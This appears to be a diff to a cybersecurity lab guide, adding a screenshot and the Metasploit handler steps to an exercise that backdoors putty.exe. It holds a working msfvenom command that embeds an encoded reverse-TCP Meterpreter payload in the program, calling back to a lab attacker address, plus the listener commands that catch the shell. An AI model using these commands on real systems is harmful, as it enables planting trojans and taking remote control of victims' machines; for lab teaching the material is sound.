@@ -325,7 +325,18 @@ echo -e "search cyber.local\nnameserver 10.0.17.2\nnameserver 8.8.8.8" | sudo te
 sudo msfvenom -a x86 --platform windows -x putty.exe -k -p windows/meterpreter/reverse_tcp lhost=10.0.17.25 lport=5555 -e x86/shikata_ga_nai -i 3 -b "\x00" -f exe -o puttyX.exe
 ```
 
+* Output Screenshot:
+<img width="1509" height="902" alt="image" src="https://github.com/user-attachments/assets/60ae22eb-c5b4-4981-8459-545097a04cf5" />
 
+* Since we have selected a `reverse meterpreter` payload, we need to setup the exploit handler to handle the connection back to our attacking (Kali) machine:
+```
+msfconsole -q
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_tcp
+set LHOST 10.0.17.25
+set LPORT 5555
+exploit
+```
 
 4. Set up your Metasploit listener to receive the connection  
 5. Execute the backdoored program on your Windows 10 VM  
